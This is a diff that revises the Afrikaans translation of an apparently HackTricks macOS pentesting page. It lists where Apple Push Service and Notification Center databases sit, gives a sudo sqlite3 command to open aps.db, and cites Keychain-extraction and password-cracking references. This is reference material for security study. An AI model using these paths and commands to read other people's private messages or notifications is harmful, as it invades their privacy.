 Die voorkeure is in `/Library/Preferences/com.apple.apsd.plist` geleë.
 
-Daar is ’n plaaslike databasis van boodskappe in macOS by `/Library/Application\ Support/ApplePushService/aps.db` en in iOS by `/var/mobile/Library/ApplePushService`. Dit het 3 tabelle: `incoming_messages`, `outgoing_messages` en `channel`.
+Daar is ’n plaaslike boodskapdatabasis in macOS by `/Library/Application\ Support/ApplePushService/aps.db` en in iOS by `/var/mobile/Library/ApplePushService`. Dit het 3 tabelle: `incoming_messages`, `outgoing_messages` en `channel`.
 
 ```bash
 sudo sqlite3 /Library/Application\ Support/ApplePushService/aps.db
 ```
 
-Dit is ook moontlik om inligting oor die daemon en verbindings te verkry deur:
+Dit is ook moontlik om inligting oor die daemon en verbindings te bekom deur die volgende te gebruik:
 
 ```bash
 /System/Library/PrivateFrameworks/ApplePushService.framework/apsctl status
 ```
 
-## Gebruikerskennisgewings
+## <span class="translation-source-anchor" id="user-notifications"></span>Gebruikerskennisgewings
 
-Dit is kennisgewings wat die gebruiker op die skerm moet sien:
+Dit is kennisgewings wat die gebruiker op die skerm behoort te sien:
 
-- **`CFUserNotification`**: Hierdie API bied ’n manier om ’n opspringvenster met ’n boodskap op die skerm te wys.
-- **The Bulletin Board**: Dit wys in iOS ’n banier wat verdwyn en in die Notification Center gestoor word.
-- **`NSUserNotificationCenter`**: Die verouderde kennisgewingsentrumdiens op macOS. Op ouer weergawes is die databasis gewoonlik hier: `/var/folders/<user temp>/0/com.apple.notificationcenter/db2/db`; op Sequoia en later is dit verskuif na `~/Library/Group Containers/group.com.apple.usernoted/db2/db`.
+- **`CFUserNotification`**: Hierdie API bied ’n manier om ’n opspringvenster met ’n boodskap op die skerm te vertoon.
+- **Die Bulletin Board**: Dit vertoon ’n banier in iOS wat verdwyn en in die Kennisgewingsentrum gestoor word.
+- **`NSUserNotificationCenter`**: Die verouderde kennisgewingsentrumdiens op macOS. In ouer weergawes is die databasis gewoonlik by `/var/folders/<user temp>/0/com.apple.notificationcenter/db2/db`; op Sequoia en later is dit verskuif na `~/Library/Group Containers/group.com.apple.usernoted/db2/db`.
 
 ## <span class="translation-source-anchor" id="references"></span>Verwysings
 
-- [1] [HelpNetSecurity – macOS gcore-reg het onttrekking van die Keychain-hoofsleutel toegelaat (CVE-2025-24204)](https://www.helpnetsecurity.com/2025/09/04/macos-gcore-vulnerability-cve-2025-24204/)
-- [2] [Apple Platform Security – Beskerming van Keychain-data](https://support.apple.com/guide/security/keychain-data-protection-secb0694df1a/web)
-- [3] [Rapid7 – Bekendmaking van Notification Center SQLite-data (CVE-2024-44292 et al.)](https://www.rapid7.com/db/vulnerabilities/apple-osx-notificationcenter-cve-2024-44292/)
-- [4] [9to5Mac – Apple spreek kommer oor privaatheid rondom Notification Center-databasis in macOS Sequoia aan](https://9to5mac.com/2024/09/01/security-bite-apple-addresses-privacy-concerns-around-notification-center-database-in-macos-sequoia/)
-- [5] [SRA Labs – macOS-wagwoordkraking](https://labs.sra.io/posts/macospasswordcracking)
-- [6] [Hashcat-voorbeeldhashes – macOS v10.8+ (PBKDF2-SHA512)](https://hashcat.net/wiki/doku.php?id=example_hashes)
+- [1] [HelpNetSecurity – macOS-gcore-regte het die onttrekking van die Keychain-hoofsleutel toegelaat (CVE-2025-24204)](https://www.helpnetsecurity.com/2025/09/04/macos-gcore-vulnerability-cve-2025-24204/)
+- [2] [Apple-platformsekuriteit – Keychain-databeskerming](https://support.apple.com/guide/security/keychain-data-protection-secb0694df1a/web)
+- [3] [Rapid7 – SQLite-openbaarmaking in Kennisgewingsentrum (CVE-2024-44292 et al.)](https://www.rapid7.com/db/vulnerabilities/apple-osx-notificationcenter-cve-2024-44292/)
+- [4] [9to5Mac – Apple spreek kommer oor privaatheid rondom die Kennisgewingsentrum-databasis in macOS Sequoia aan](https://9to5mac.com/2024/09/01/security-bite-apple-addresses-privacy-concerns-around-notification-center-database-in-macos-sequoia/)
+- [5] [SRA Labs – Wagwoordkraking op macOS](https://labs.sra.io/posts/macospasswordcracking)
+- [6] [Hashcat-voorbeeld-hashes – macOS v10.8+ (PBKDF2-SHA512)](https://hashcat.net/wiki/doku.php?id=example_hashes)
 
 {{#include ../../../banners/hacktricks-training.md}}
